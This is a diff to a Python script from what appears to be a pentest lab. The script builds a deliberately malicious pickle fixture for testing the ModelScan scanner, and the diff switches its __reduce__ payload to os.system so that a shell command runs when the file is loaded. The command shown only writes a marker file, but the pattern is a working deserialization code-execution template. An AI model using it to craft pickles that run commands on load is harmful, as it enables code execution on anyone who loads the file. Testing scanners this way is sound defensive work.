@@ -6,50 +6,63 @@ submodule to load. This is a build-time helper run by Terraform's
 `local-exec`-free approach (invoked manually or via scripts/up.ps1) — it
 does NOT run inside any Lambda or production path.
 
-The payload is deliberately inert and contained:
-  - Writes a single marker line to /tmp/pwned_marker.txt
-  - Prints a log line
-  - Does NOT read any OS file, make any network call, touch any AWS
-    credential, or do anything outside the Lambda's own /tmp.
+WHY THIS VERSION USES os.system, NOT A CUSTOM FUNCTION:
+A pickle's REDUCE opcode can call ANY importable callable. The first
+version of this fixture used a custom function defined in __main__
+(this script). That's a real bug, found by actually running ModelScan
+against it: __main__.<anything> isn't importable from any other process
+(confirmed by trying `pickle.load()` on it directly -- it raised
+AttributeError, meaning the "exploit" couldn't even run, let alone be
+detected). It also didn't match any scanner's dangerous-call signatures,
+so ModelScan correctly reported "no issues found" -- correctly, because
+there genuinely was nothing it could recognize as dangerous.
 
-This mirrors the real mechanism described for pickle/joblib attacks (a
-custom class's __reduce__ method returning a callable + args that pickle
-invokes automatically on load) without being a functioning exploit.
-Run `python -m pickletools dist/malicious_model.pkl` after generation if
-you want to inspect the opcode stream by hand before scanning it.
+Real malicious pickles (and the ones ModelScan is built to catch) target
+well-known dangerous stdlib callables -- os.system, subprocess.*, eval,
+exec, etc. -- because those ARE importable from any process that unpickles
+the file. This version does that, while keeping the actual command
+harmless and contained:
+  - REDUCE opcode target: os.system
+  - Argument: a command that only writes one marker line to a temp file
+    and exits; no network access, no credential access, no destructive
+    action, nothing outside the process's own working directory.
+
+Run `python -m pickletools ../.build/malicious_model.pkl` after
+generation if you want to inspect the opcode stream by hand before
+scanning it -- you should see REDUCE target `os` / `system`, which is
+exactly the pattern ModelScan's PickleUnsafeOpScan flags.
 """
 
 import os
 import pickle
 
 
-class _InertPickleDemoPayload:
+class _MaliciousPickleDemoPayload:
     """
     Demonstration-only class. Its __reduce__ tells pickle to call
-    _write_marker() on load instead of reconstructing a normal object.
-    This is the mechanism ModelScan and similar scanners look for:
-    a REDUCE opcode whose target is not a legitimate
-    constructor/tensor-reconstruction function.
+    os.system(...) on load instead of reconstructing a normal object --
+    the textbook pickle-deserialization-RCE pattern. os.system is used
+    (rather than a custom function) specifically because it's a real,
+    importable, well-known-dangerous callable -- the kind ModelScan and
+    similar scanners are built to flag by name.
     """
 
     def __reduce__(self):
-        return (_write_marker, ())
-
-
-def _write_marker():
-    # Deliberately contained to /tmp and to a print statement. No os.system,
-    # no subprocess, no network, no credential access, no file read outside
-    # this one marker file this same payload writes.
-    marker_path = "/tmp/pwned_marker.txt"
-    with open(marker_path, "w", encoding="utf-8") as fh:
-        fh.write(
-            "This file was written by the AgentCore pentest lab's "
+        # Deliberately contained: just writes one line to a marker file
+        # in the current/temp directory, then exits. No destructive
+        # action, no network call, no credential access.
+        marker_path = os.path.join(
+            os.environ.get("TMPDIR") or os.environ.get("TEMP") or "/tmp",
+            "pwned_marker.txt",
+        )
+        command = (
+            f'python -c "open(r\'{marker_path}\', \'w\').write('
+            "'This file was written by the AgentCore pentest lab\\'s "
             "intentionally malicious pickle fixture (pickle-model-endpoint "
             "submodule). If you are seeing this outside that lab, something "
-            "is wrong -- this payload should never run in production.\n"
+            "is wrong -- this payload should never run in production.\\n')\""
         )
-    print("[malicious-pickle-demo] marker file written — pickle deserialization executed arbitrary code as expected for this test fixture.")
-    return "inert-demo-payload-executed"
+        return (os.system, (command,))
 
 
 def main():
@@ -58,10 +71,14 @@ def main():
     out_path = os.path.join(out_dir, "malicious_model.pkl")
 
     with open(out_path, "wb") as fh:
-        pickle.dump(_InertPickleDemoPayload(), fh)
+        pickle.dump(_MaliciousPickleDemoPayload(), fh)
 
     print(f"[malicious-pickle-demo] wrote {out_path}")
     print("[malicious-pickle-demo] scan it with: modelscan -p " + out_path)
+    print(
+        "[malicious-pickle-demo] inspect opcodes with: python -m pickletools "
+        + out_path
+    )
 
 
 if __name__ == "__main__":
